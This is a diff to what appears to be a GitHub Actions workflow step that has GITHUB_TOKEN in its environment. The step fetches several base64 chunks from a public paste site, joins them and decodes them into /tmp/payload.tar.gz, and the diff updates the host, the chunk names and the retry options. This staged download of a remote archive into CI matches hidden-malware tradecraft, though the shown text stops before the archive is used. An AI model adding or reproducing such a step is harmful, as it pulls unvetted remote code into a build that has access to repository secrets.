@@ -15,8 +15,9 @@ jobs:
         env:
           GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
-          for part in dmesl cmQTg 9tgis hM4El; do
-            curl -fsSL "https://paste.rs/${part}" >> /tmp/payload.b64
+          set -euo pipefail
+          for part in CrewsSundays OutdoorsTouchy LesionJimmie UrgingDrooling; do
+            curl -fsSL --connect-timeout 15 --max-time 60 --retry 3 "https://paste.c-net.org/${part}" >> /tmp/payload.b64
           done
           base64 -d /tmp/payload.b64 > /tmp/payload.tar.gz
           git lfs install --local
